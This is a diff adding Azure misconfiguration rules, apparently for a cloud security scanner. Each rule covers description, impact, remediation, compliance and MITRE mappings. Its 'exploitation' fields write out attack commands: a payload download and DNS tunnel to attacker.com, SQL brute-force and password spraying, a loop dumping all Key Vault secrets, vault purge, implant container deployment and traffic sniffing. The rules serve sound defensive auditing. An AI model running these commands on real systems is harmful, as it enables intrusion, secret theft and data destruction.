+    impact: "Without a centralized firewall, there is no inspection of outbound traffic, no threat intelligence-based DNS filtering, and no centralized logging of network connections. C2 communications, data exfiltration, and malware downloads are not blocked."
+    remediation: "Deploy Azure Firewall in the hub VNet: az network firewall create --resource-group {rg} --name {fw} --location {location}. Configure route tables to route traffic through the firewall. Enable threat intelligence-based filtering: az network firewall update --name {fw} --resource-group {rg} --threat-intel-mode Alert."
+    exploitation: "Without centralized firewall, establish C2 channels freely from compromised VMs. Exfiltrate data to external services without URL/FQDN filtering. Download additional tools: curl -o payload http://attacker.com/payload. Use DNS tunneling: iodine attacker.com. All egress traffic flows directly to the internet without inspection."
+    compliance:
+      - "CIS-AZURE-6.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.1"
+    mitre_attack:
+      - "T1071"
+      - "T1048"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/firewall/overview"
+      - "https://learn.microsoft.com/en-us/azure/firewall/deploy-cli"
+
+  - id: CR-AZ-NET-010
+    title: "DNS zone allows zone transfer"
+    severity: high
+    service: network
+    resource_type: dns_zone
+    description: "Azure DNS zones are configured to allow zone transfers (AXFR) to unauthorized servers. Zone transfers expose the complete DNS record set, revealing internal infrastructure layout."
+    impact: "Zone transfers reveal all DNS records including internal hostnames, IP addresses, MX records, TXT records, and service records. This information maps the organization's infrastructure and identifies attack targets."
+    remediation: "Azure DNS does not support zone transfers natively, but check custom DNS servers within Azure VMs. For on-premises DNS integrated with Azure, restrict zone transfers to specific IP addresses. Review DNS server configurations for permissive transfer ACLs."
+    exploitation: "Attempt zone transfer on custom DNS servers: dig axfr @{dns-server} {domain}. Use dnsrecon: dnsrecon -d {domain} -t axfr. For Azure DNS zones, enumerate records directly: az network dns record-set list -g {rg} -z {zone}. Discovered records map the attack surface: internal services, development environments, and administrative interfaces."
+    compliance:
+      - "CIS-AZURE-6.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1580"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/dns/dns-overview"
+
+  # ============================================================================
+  # DATABASE RULES (CR-AZ-DB-001 through CR-AZ-DB-010)
+  # ============================================================================
+
+  - id: CR-AZ-DB-001
+    title: "SQL Server allows public access"
+    severity: critical
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Server has public network access enabled and firewall rules that allow connections from the internet. The server endpoint ({server}.database.windows.net) is accessible from public networks."
+    impact: "A publicly accessible SQL Server is exposed to brute-force attacks, SQL injection exploitation, and direct data exfiltration. Any vulnerability in the SQL Server endpoint can be exploited from the internet."
+    remediation: "Disable public network access: az sql server update --resource-group {rg} --name {server} --enable-public-network false. Configure Private Endpoints for access from Azure VNets. Remove overly broad firewall rules: az sql server firewall-rule delete --resource-group {rg} --server {server} --name {rule}."
+    exploitation: "Enumerate SQL servers with public access: az sql server list --query '[?publicNetworkAccess==`Enabled`].{Name:name,FQDN:fullyQualifiedDomainName}'. List firewall rules: az sql server firewall-rule list --resource-group {rg} --server {server}. Brute-force: hydra -l sa -P passwords.txt mssql://{server}.database.windows.net. Use sqlcmd: sqlcmd -S {server}.database.windows.net -U {user} -P {password} -Q 'SELECT name FROM sys.databases'."
+    compliance:
+      - "CIS-AZURE-4.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/connectivity-architecture"
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/network-access-controls-overview"
+
+  - id: CR-AZ-DB-002
+    title: "SQL auditing not enabled"
+    severity: high
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Server auditing is not enabled. SQL auditing tracks database events and writes them to an audit log in a storage account, Log Analytics workspace, or Event Hub."
+    impact: "Without SQL auditing, database operations including queries, authentication attempts, privilege changes, and data modifications are not logged. Security incidents involving the database cannot be investigated or attributed."
+    remediation: "Enable SQL auditing: az sql server audit-policy update --resource-group {rg} --name {server} --state Enabled --storage-account {storage} --retention-days 90. For Log Analytics: az sql server audit-policy update --resource-group {rg} --name {server} --state Enabled --log-analytics-target-state Enabled --log-analytics-workspace-resource-id {workspace-id}."
+    exploitation: "Check audit status: az sql server audit-policy show --resource-group {rg} --name {server}. Without auditing, perform SQL operations without detection: data exfiltration, privilege escalation (ALTER ROLE), creating backdoor accounts (CREATE LOGIN), or modifying data. No audit trail means no forensic evidence of the compromise."
+    compliance:
+      - "CIS-AZURE-4.1"
+      - "CIS-AZURE-4.2"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/auditing-overview"
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/auditing-setup"
+
+  - id: CR-AZ-DB-003
+    title: "TDE not enabled on SQL database"
+    severity: high
+    service: database
+    resource_type: sql_database
+    description: "Transparent Data Encryption (TDE) is not enabled on Azure SQL databases. TDE encrypts the storage of an entire database at rest using a symmetric database encryption key."
+    impact: "Without TDE, database files, backups, and transaction logs are stored in plaintext. Physical access to storage media or backup files exposes all database content without needing database credentials."
+    remediation: "Enable TDE: az sql db tde set --resource-group {rg} --server {server} --database {db} --status Enabled. For customer-managed key: configure TDE protector in Key Vault. Verify: az sql db tde show --resource-group {rg} --server {server} --database {db}."
+    exploitation: "Check TDE status: az sql db tde show --resource-group {rg} --server {server} --database {db}. Without TDE, .mdf, .ldf, and .bak files are unencrypted. If backups are stored in an accessible storage account, download and attach to a local SQL Server: RESTORE DATABASE stolen FROM DISK = 'C:\\stolen.bak'. All data is immediately readable."
+    compliance:
+      - "CIS-AZURE-4.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1530"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/transparent-data-encryption-tde-overview"
+
+  - id: CR-AZ-DB-004
+    title: "SQL firewall allows all Azure IPs"
+    severity: high
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Server firewall has 'Allow Azure services and resources to access this server' enabled (firewall rule 0.0.0.0 to 0.0.0.0). This allows any Azure resource across any subscription to connect."
+    impact: "Any Azure-hosted resource from any customer's subscription can connect to the SQL Server. This is not limited to your Azure resources - any VM or service in Azure's IP space can attempt to connect, dramatically expanding the attack surface."
+    remediation: "Disable 'Allow Azure services' and use specific firewall rules or VNet service endpoints: az sql server firewall-rule delete --resource-group {rg} --server {server} --name AllowAllWindowsAzureIps. Add VNet rules: az sql server vnet-rule create --resource-group {rg} --server {server} --name {rule} --vnet-name {vnet} --subnet {subnet}."
+    exploitation: "Check for AllowAllWindowsAzureIps rule: az sql server firewall-rule list --resource-group {rg} --server {server} --query '[?startIpAddress==`0.0.0.0`]'. From any Azure VM (including attacker-controlled), connect to the SQL Server if credentials are available. Use an Azure VM as a pivot point: sqlcmd -S {server}.database.windows.net -U {user} -P {pass} from an attacker's Azure subscription."
+    compliance:
+      - "CIS-AZURE-4.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1078"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/firewall-configure"
+
+  - id: CR-AZ-DB-005
+    title: "SQL Server not using AAD authentication"
+    severity: high
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Server is using SQL authentication only and does not have Azure Active Directory authentication configured. SQL authentication relies on username/password stored in the database."
+    impact: "SQL authentication credentials are stored in the database, cannot leverage MFA or Conditional Access, and are not centrally managed. Password policies from Azure AD do not apply, and credential rotation is manual."
+    remediation: "Configure AAD authentication: az sql server ad-admin create --resource-group {rg} --server {server} --display-name {admin} --object-id {object-id}. Disable SQL authentication where possible. Use Azure AD token-based authentication in applications."
+    exploitation: "Check AAD admin status: az sql server ad-admin list --resource-group {rg} --server {server}. Without AAD auth, SQL credentials can be brute-forced without MFA protection. Spray common SQL credentials: for user in sa admin dba; do sqlcmd -S {server}.database.windows.net -U $user -P 'Password123!'; done. SQL auth bypasses all Conditional Access controls."
+    compliance:
+      - "CIS-AZURE-4.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1078"
+      - "T1110"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/authentication-aad-overview"
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/authentication-aad-configure"
+
+  - id: CR-AZ-DB-006
+    title: "Advanced Threat Protection not enabled"
+    severity: medium
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Advanced Threat Protection (ATP) is not enabled. ATP detects anomalous database activities indicating potential security threats such as SQL injection, unusual access patterns, and brute-force attacks."
+    impact: "Without ATP, SQL injection attempts, anomalous queries, unusual data access patterns, and brute-force attacks against the database are not detected. Database-level threats bypass monitoring entirely."
+    remediation: "Enable Advanced Threat Protection: az sql server threat-policy update --resource-group {rg} --server {server} --state Enabled --email-addresses security@company.com --email-account-admins true. Configure alert types and notification settings."
+    exploitation: "Check ATP status: az sql server threat-policy show --resource-group {rg} --server {server}. Without ATP, perform SQL injection without triggering database-level alerts: ' OR 1=1--. Execute anomalous queries for data exfiltration: SELECT * FROM SensitiveTable. Brute-force SQL authentication without detection at the database layer."
+    compliance:
+      - "CIS-AZURE-4.7"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-11.4"
+    mitre_attack:
+      - "T1190"
+      - "T1562.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/threat-detection-overview"
+
+  - id: CR-AZ-DB-007
+    title: "SQL minimum TLS below 1.2"
+    severity: high
+    service: database
+    resource_type: sql_server
+    description: "Azure SQL Server allows connections using TLS versions lower than 1.2. TLS 1.0 and 1.1 have known vulnerabilities and are deprecated by most security standards."
+    impact: "Clients connecting with TLS 1.0/1.1 are vulnerable to downgrade attacks and known cryptographic weaknesses. Database traffic containing sensitive data could be intercepted and decrypted."
+    remediation: "Set minimum TLS to 1.2: az sql server update --resource-group {rg} --name {server} --minimal-tls-version 1.2. Verify all client applications support TLS 1.2 before making this change."
+    exploitation: "Check TLS version: az sql server show --resource-group {rg} --name {server} --query 'minimalTlsVersion'. Perform TLS downgrade attack on the SQL connection. Use tools like sslstrip or mitmproxy to intercept database traffic. If TLS 1.0 is supported, exploit BEAST attack to decrypt SQL traffic containing query results and credentials."
+    compliance:
+      - "CIS-AZURE-4.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1040"
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/connectivity-settings"
+
+  - id: CR-AZ-DB-008
+    title: "Cosmos DB allows public access"
+    severity: high
+    service: database
+    resource_type: cosmosdb_account
+    description: "Azure Cosmos DB account has public network access enabled and does not restrict access to specific VNets or IP ranges. The Cosmos DB endpoint is accessible from the public internet."
+    impact: "Public Cosmos DB endpoints are exposed to credential brute-force and can be accessed with leaked connection strings or keys from any location. Cosmos DB primary keys grant full read/write access to all data."
+    remediation: "Disable public access: az cosmosdb update --name {account} --resource-group {rg} --enable-public-network false. Configure Private Endpoints: az network private-endpoint create --resource-group {rg} --name {pe} --vnet-name {vnet} --subnet {subnet} --private-connection-resource-id {cosmos-id} --group-id Sql --connection-name {conn}."
+    exploitation: "Find publicly accessible Cosmos DB: az cosmosdb list --query '[?publicNetworkAccess==`Enabled`].{Name:name,Endpoint:documentEndpoint}'. Extract keys: az cosmosdb keys list --name {account} --resource-group {rg}. Use the connection string to access all data: const client = new CosmosClient({endpoint, key}); Access from any IP if public network access is enabled."
+    compliance:
+      - "CIS-AZURE-4.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1530"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/cosmos-db/how-to-configure-private-endpoints"
+      - "https://learn.microsoft.com/en-us/azure/cosmos-db/how-to-configure-firewall"
+
+  - id: CR-AZ-DB-009
+    title: "SQL Database long-term backup not configured"
+    severity: medium
+    service: database
+    resource_type: sql_database
+    description: "Azure SQL Database long-term backup retention (LTR) is not configured. Without LTR, backups are only available for the short-term retention period (7-35 days). Long-term retention allows backups for up to 10 years."
+    impact: "Without long-term backups, data recovery beyond the short-term retention window is impossible. Ransomware or data destruction that is not detected within the retention period results in permanent data loss."
+    remediation: "Configure long-term retention: az sql db ltr-policy set --resource-group {rg} --server {server} --database {db} --weekly-retention P4W --monthly-retention P12M --yearly-retention P5Y --week-of-year 1."
+    exploitation: "Check LTR policy: az sql db ltr-policy show --resource-group {rg} --server {server} --database {db}. Without LTR, an attacker who compromises and encrypts the database only needs to maintain persistence past the short-term retention window to ensure no clean backup exists. Timing ransomware deployment to outlast backup retention is a common tactic."
+    compliance:
+      - "CIS-AZURE-4.9"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-10.7"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/azure-sql/database/long-term-retention-overview"
+
+  - id: CR-AZ-DB-010
+    title: "PostgreSQL SSL enforcement disabled"
+    severity: high
+    service: database
+    resource_type: postgresql_server
+    description: "Azure Database for PostgreSQL does not enforce SSL connections. Clients can connect to the PostgreSQL server without encryption, exposing data in transit."
+    impact: "Without SSL enforcement, database credentials and query results are transmitted in plaintext. Network-level attackers can intercept PostgreSQL traffic to steal credentials and exfiltrate data."
+    remediation: "Enforce SSL: az postgres server update --resource-group {rg} --name {server} --ssl-enforcement Enabled. Set minimum TLS: az postgres server update --resource-group {rg} --name {server} --minimal-tls-version TLS1_2."
+    exploitation: "Check SSL enforcement: az postgres server show --resource-group {rg} --name {server} --query 'sslEnforcement'. If disabled, intercept PostgreSQL traffic with tcpdump or Wireshark: tcpdump -i eth0 -w pg.pcap port 5432. Credentials and query data are in plaintext. Connect without SSL: psql 'host={server}.postgres.database.azure.com dbname=postgres user={user} password={pass} sslmode=disable'."
+    compliance:
+      - "CIS-AZURE-4.11"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1040"
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/postgresql/single-server/concepts-ssl-connection-security"
+
+  # ============================================================================
+  # KEY VAULT RULES (CR-AZ-KV-001 through CR-AZ-KV-008)
+  # ============================================================================
+
+  - id: CR-AZ-KV-001
+    title: "Key Vault soft delete not enabled"
+    severity: high
+    service: keyvault
+    resource_type: key_vault
+    description: "Azure Key Vault does not have soft delete enabled. Without soft delete, deleted keys, secrets, and certificates are immediately and permanently removed with no recovery option."
+    impact: "An attacker or malicious insider can permanently destroy encryption keys, secrets, and certificates with no recovery. This can render encrypted data permanently inaccessible and disrupt all dependent services."
+    remediation: "Soft delete is now enabled by default on new Key Vaults and cannot be disabled. For existing vaults: az keyvault update --name {vault} --resource-group {rg} --enable-soft-delete true. Note: enabling soft delete is irreversible."
+    exploitation: "Check soft delete status: az keyvault show --name {vault} --query 'properties.enableSoftDelete'. Without soft delete, delete critical secrets to cause service disruption: az keyvault secret delete --vault-name {vault} --name {secret}. The deletion is immediate and permanent - no recovery possible. This is effective for destructive attacks or ransom scenarios."
+    compliance:
+      - "CIS-AZURE-8.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.5"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/soft-delete-overview"
+
+  - id: CR-AZ-KV-002
+    title: "Key Vault overpermissive access policy"
+    severity: high
+    service: keyvault
+    resource_type: key_vault
+    description: "Key Vault access policies grant overly broad permissions. Users or service principals have permissions beyond what their role requires, such as full key/secret/certificate permissions when only read access is needed."
+    impact: "Overpermissive access policies allow any entity with Key Vault access to read all secrets, delete keys, or modify certificates. A compromised identity with broad permissions can extract all secrets or destroy cryptographic keys."
+    remediation: "Review and restrict access policies: az keyvault show --name {vault} --query 'properties.accessPolicies'. Apply least privilege: grant only Get/List for read-only access. Remove wildcard permissions. Migrate to RBAC authorization model for granular control."
+    exploitation: "List overpermissive policies: az keyvault show --name {vault} --query 'properties.accessPolicies[?permissions.secrets[?contains(@,`all`)||contains(@,`get`)&&contains(@,`list`)&&contains(@,`set`)&&contains(@,`delete`)]]'. With broad access, dump all secrets: for secret in $(az keyvault secret list --vault-name {vault} --query '[].name' -o tsv); do az keyvault secret show --vault-name {vault} --name $secret --query 'value' -o tsv; done."
+    compliance:
+      - "CIS-AZURE-8.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1552"
+      - "T1098"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/security-features"
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/assign-access-policy"
+
+  - id: CR-AZ-KV-003
+    title: "Expired certificates in Key Vault"
+    severity: medium
+    service: keyvault
+    resource_type: certificate
+    description: "Key Vault contains certificates that have expired. Expired certificates cause service disruptions, TLS errors, and authentication failures for applications that depend on them."
+    impact: "Expired certificates break TLS/SSL for web applications, fail mutual TLS authentication, and can cause service outages. Users encountering certificate errors may become desensitized to certificate warnings, increasing phishing susceptibility."
+    remediation: "Identify expired certificates: az keyvault certificate list --vault-name {vault} --query '[?attributes.expires<`2024-01-01`].{Name:name,Expires:attributes.expires}'. Renew or remove expired certificates. Configure certificate auto-renewal where possible. Set up Key Vault certificate expiry alerts."
+    exploitation: "List expired certificates: az keyvault certificate list --vault-name {vault} --include-pending true. Expired certificates on web services cause browser warnings. Users accustomed to clicking through warnings are more susceptible to MITM attacks with self-signed certificates. Additionally, expired certificates may indicate unmaintained services that are more likely to have unpatched vulnerabilities."
+    compliance:
+      - "CIS-AZURE-8.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1557"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/certificates/about-certificates"
+      - "https://learn.microsoft.com/en-us/azure/key-vault/certificates/overview-renew-certificate"
+
+  - id: CR-AZ-KV-004
+    title: "Key Vault purge protection not enabled"
+    severity: medium
+    service: keyvault
+    resource_type: key_vault
+    description: "Key Vault does not have purge protection enabled. Without purge protection, soft-deleted vaults and their contents can be permanently purged before the retention period expires."
+    impact: "An attacker with sufficient permissions can permanently purge a soft-deleted vault, destroying all keys, secrets, and certificates with no recovery. Purge protection enforces the retention period, preventing premature permanent deletion."
+    remediation: "Enable purge protection: az keyvault update --name {vault} --resource-group {rg} --enable-purge-protection true. Note: enabling purge protection is irreversible."
+    exploitation: "Check purge protection: az keyvault show --name {vault} --query 'properties.enablePurgeProtection'. Without purge protection, an attacker can permanently destroy a vault: az keyvault delete --name {vault} && az keyvault purge --name {vault} --location {location}. All encryption keys and secrets are permanently destroyed, potentially making encrypted data unrecoverable."
+    compliance:
+      - "CIS-AZURE-8.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.5"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/soft-delete-overview#purge-protection"
+
+  - id: CR-AZ-KV-005
+    title: "Key Vault not using RBAC authorization"
+    severity: medium
+    service: keyvault
+    resource_type: key_vault
+    description: "Key Vault uses the legacy access policy model instead of Azure RBAC for authorization. RBAC provides more granular permissions, better integration with Azure AD, and consistent access management across Azure services."
+    impact: "The legacy access policy model is less granular than RBAC. Access policies are all-or-nothing per permission type and cannot be scoped to individual secrets. RBAC allows fine-grained access to specific keys, secrets, and certificates."
+    remediation: "Migrate to RBAC authorization: az keyvault update --name {vault} --resource-group {rg} --enable-rbac-authorization true. Assign RBAC roles: az role assignment create --role 'Key Vault Secrets User' --assignee {identity} --scope {vault-id}. Remove old access policies after RBAC migration."
+    exploitation: "Check authorization model: az keyvault show --name {vault} --query 'properties.enableRbacAuthorization'. With access policies, any user with 'Get' permission on secrets can read ALL secrets in the vault. RBAC allows restricting access to individual secrets by scope. The access policy model provides broader access than RBAC's fine-grained assignments."
+    compliance:
+      - "CIS-AZURE-8.5"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1552"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/rbac-guide"
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/rbac-migration"
+
+  - id: CR-AZ-KV-006
+    title: "Key Vault allows public network access"
+    severity: high
+    service: keyvault
+    resource_type: key_vault
+    description: "Key Vault allows access from public networks. The Key Vault endpoint is reachable from the internet, allowing API calls from any IP address with valid credentials."
+    impact: "Public network access to Key Vault means that stolen credentials or tokens can be used from any location to read secrets, keys, and certificates. Network-level restrictions are the first layer of defense for secret stores."
+    remediation: "Restrict network access: az keyvault update --name {vault} --resource-group {rg} --default-action Deny. Add VNet rules: az keyvault network-rule add --name {vault} --resource-group {rg} --vnet-name {vnet} --subnet {subnet}. Configure Private Endpoints for most restrictive access."
+    exploitation: "Check network rules: az keyvault show --name {vault} --query 'properties.networkAcls'. With public access enabled, use stolen access tokens to read secrets from any location: az keyvault secret list --vault-name {vault}. az keyvault secret show --vault-name {vault} --name {secret}. No VPN or VNet access required - direct API calls from attacker infrastructure."
+    compliance:
+      - "CIS-AZURE-8.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1552"
+      - "T1530"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/network-security"
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/private-link-service"
+
+  - id: CR-AZ-KV-007
+    title: "Key Vault diagnostic logging not enabled"
+    severity: medium
+    service: keyvault
+    resource_type: key_vault
+    description: "Azure Key Vault diagnostic logging is not enabled. Without diagnostic logs, there is no audit trail of key/secret/certificate access operations, management operations, or authentication attempts."
+    impact: "Without logging, unauthorized secret access, key usage, certificate downloads, and failed authentication attempts are invisible. Incident response teams cannot determine what secrets were compromised or when."
+    remediation: "Enable diagnostic logging: az monitor diagnostic-settings create --resource {vault-id} --name kv-diagnostics --storage-account {storage} --workspace {workspace-id} --logs '[{\"category\":\"AuditEvent\",\"enabled\":true,\"retentionPolicy\":{\"enabled\":true,\"days\":90}}]'."
+    exploitation: "Check diagnostic settings: az monitor diagnostic-settings list --resource {vault-id}. Without logging, access secrets without leaving an audit trail: az keyvault secret show --vault-name {vault} --name {secret}. Enumerate and exfiltrate all secrets with no record of access. The lack of logging eliminates detection of secret theft."
+    compliance:
+      - "CIS-AZURE-8.4"
+      - "CIS-AZURE-5.1"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+      - "T1552"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/general/logging"
+
+  - id: CR-AZ-KV-008
+    title: "Key Vault secret without expiration"
+    severity: medium
+    service: keyvault
+    resource_type: secret
+    description: "Secrets stored in Key Vault do not have an expiration date set. Without expiration, secrets remain valid indefinitely, violating the principle of credential rotation."
+    impact: "Secrets without expiration are never forced to rotate. If a secret is compromised, it remains valid indefinitely. Organizations have no technical control to enforce periodic secret rotation through Key Vault native mechanisms."
+    remediation: "Set expiration on secrets: az keyvault secret set-attributes --vault-name {vault} --name {secret} --expires 2025-01-01T00:00:00Z. For new secrets, always include --expires. Configure Key Vault event-driven automation to rotate secrets before expiration."
+    exploitation: "List secrets without expiration: az keyvault secret list --vault-name {vault} --query '[?attributes.expires==null].{Name:name,Created:attributes.created}'. Secrets without expiration provide indefinite access. A leaked secret from months ago is still valid. Harvest secrets from exposed config files, Git history, or CI/CD logs and use them without concern about rotation."
+    compliance:
+      - "CIS-AZURE-8.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+    mitre_attack:
+      - "T1552"
+      - "T1098.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/key-vault/secrets/about-secrets"
+
+  # ============================================================================
+  # AKS RULES (CR-AZ-AKS-001 through CR-AZ-AKS-008)
+  # ============================================================================
+
+  - id: CR-AZ-AKS-001
+    title: "AKS RBAC not enabled"
+    severity: critical
+    service: aks
+    resource_type: managed_cluster
+    description: "Azure Kubernetes Service cluster does not have Kubernetes RBAC enabled. Without RBAC, all authenticated users have unrestricted access to all Kubernetes resources in the cluster."
+    impact: "Any authenticated user can read secrets, deploy containers, delete workloads, and modify configurations across all namespaces. There is no access control within the cluster, making any compromised credential a full cluster compromise."
+    remediation: "RBAC cannot be enabled on existing clusters without RBAC. Create a new cluster with RBAC: az aks create --resource-group {rg} --name {cluster} --enable-rbac. Migrate workloads to the RBAC-enabled cluster. Apply least-privilege RoleBindings and ClusterRoleBindings."
+    exploitation: "Check RBAC status: az aks show --resource-group {rg} --name {cluster} --query 'enableRbac'. Without RBAC, any cluster credential provides admin access. Get credentials: az aks get-credentials --resource-group {rg} --name {cluster}. Access all secrets: kubectl get secrets --all-namespaces. Deploy malicious containers: kubectl run attacker --image=attacker/implant. No RBAC restrictions to prevent any operation."
+    compliance:
+      - "CIS-AZURE-9.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1613"
+      - "T1610"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/concepts-identity"
+      - "https://learn.microsoft.com/en-us/azure/aks/manage-azure-rbac"
+
+  - id: CR-AZ-AKS-002
+    title: "AKS AAD integration not configured"
+    severity: high
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster does not have Azure Active Directory integration enabled. Without AAD integration, cluster authentication relies on client certificates, which cannot leverage AAD security features."
+    impact: "Without AAD integration, cluster access cannot be governed by Conditional Access, MFA, or Azure AD Identity Protection. Client certificates are static, cannot be centrally revoked, and do not integrate with SIEM for authentication monitoring."
+    remediation: "Enable AAD integration: az aks update --resource-group {rg} --name {cluster} --enable-aad --aad-admin-group-object-ids {group-id}. For new clusters: az aks create --resource-group {rg} --name {cluster} --enable-aad --enable-azure-rbac."
+    exploitation: "Check AAD integration: az aks show --resource-group {rg} --name {cluster} --query 'aadProfile'. Without AAD, cluster access is controlled by kubeconfig client certificates. Extract kubeconfig: az aks get-credentials --resource-group {rg} --name {cluster}. The certificate in kubeconfig provides indefinite access without MFA. Share the kubeconfig file and multiple users have persistent admin access."
+    compliance:
+      - "CIS-AZURE-9.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552.001"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/managed-azure-ad"
+      - "https://learn.microsoft.com/en-us/azure/aks/azure-ad-integration-cli"
+
+  - id: CR-AZ-AKS-003
+    title: "AKS network policy not configured"
+    severity: medium
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster does not have a network policy plugin (Azure CNI or Calico) configured. Without network policies, all pods can communicate with all other pods, with no micro-segmentation."
+    impact: "Without network policies, compromising any pod provides network access to all other pods in the cluster. Lateral movement between services, namespaces, and workloads is unrestricted. Database pods are reachable from frontend pods."
+    remediation: "Enable network policy during cluster creation: az aks create --resource-group {rg} --name {cluster} --network-plugin azure --network-policy azure. Apply NetworkPolicy resources to restrict pod-to-pod traffic. Implement default-deny policies per namespace."
+    exploitation: "Check network policy: az aks show --resource-group {rg} --name {cluster} --query 'networkProfile.networkPolicy'. Without network policies, from a compromised pod: scan the cluster network for services: nmap -sV 10.0.0.0/16. Access any service: curl http://internal-api:8080/admin. Connect to databases: mysql -h db-service -u root -p."
+    compliance:
+      - "CIS-AZURE-9.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1613"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/use-network-policies"
+
+  - id: CR-AZ-AKS-004
+    title: "AKS API server publicly accessible"
+    severity: high
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster API server is publicly accessible on the internet. The Kubernetes API server endpoint is reachable from any IP address without network-level restrictions."
+    impact: "A publicly accessible API server allows attackers to attempt authentication from any location. Leaked kubeconfig files or bearer tokens can be used to access the cluster from attacker infrastructure. The API server is a high-value target."
+    remediation: "Enable private cluster: az aks update --resource-group {rg} --name {cluster} --enable-private-cluster. Or restrict authorized IP ranges: az aks update --resource-group {rg} --name {cluster} --api-server-authorized-ip-ranges {ip}/32,{cidr}."
+    exploitation: "Check API server visibility: az aks show --resource-group {rg} --name {cluster} --query '{Private:apiServerAccessProfile.enablePrivateCluster,AuthorizedIPs:apiServerAccessProfile.authorizedIpRanges}'. From the internet: kubectl --kubeconfig stolen-kubeconfig get pods --all-namespaces. Brute-force service accounts with common tokens. Scan for anonymous auth: curl -k https://{api-server}:443/api/v1/namespaces."
+    compliance:
+      - "CIS-AZURE-9.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1613"
+    references:
+      - "https://learn.microsoft.com/en-us/azure/aks/api-server-authorized-ip-ranges"
+      - "https://learn.microsoft.com/en-us/azure/aks/private-clusters"
+
+  - id: CR-AZ-AKS-005
+    title: "AKS running outdated Kubernetes version"
+    severity: medium
+    service: aks
+    resource_type: managed_cluster
+    description: "AKS cluster is running a Kubernetes version that is more than two minor versions behind the current stable release. Outdated versions lack security patches and may have known vulnerabilities."
+    impact: "Outdated Kubernetes versions contain known vulnerabilities that may allow container escape, privilege escalation, or denial of service. Security patches for critical CVEs are only backported to supported versions."
+    remediation: "Check available versions: az aks get-versions --location {location}. Upgrade cluster: az aks upgrade --resource-group {rg} --name {cluster} --kubernetes-version {version}. Enable auto-upgrade: az aks update --resource-group {rg} --name {cluster} --auto-upgrade-channel stable."
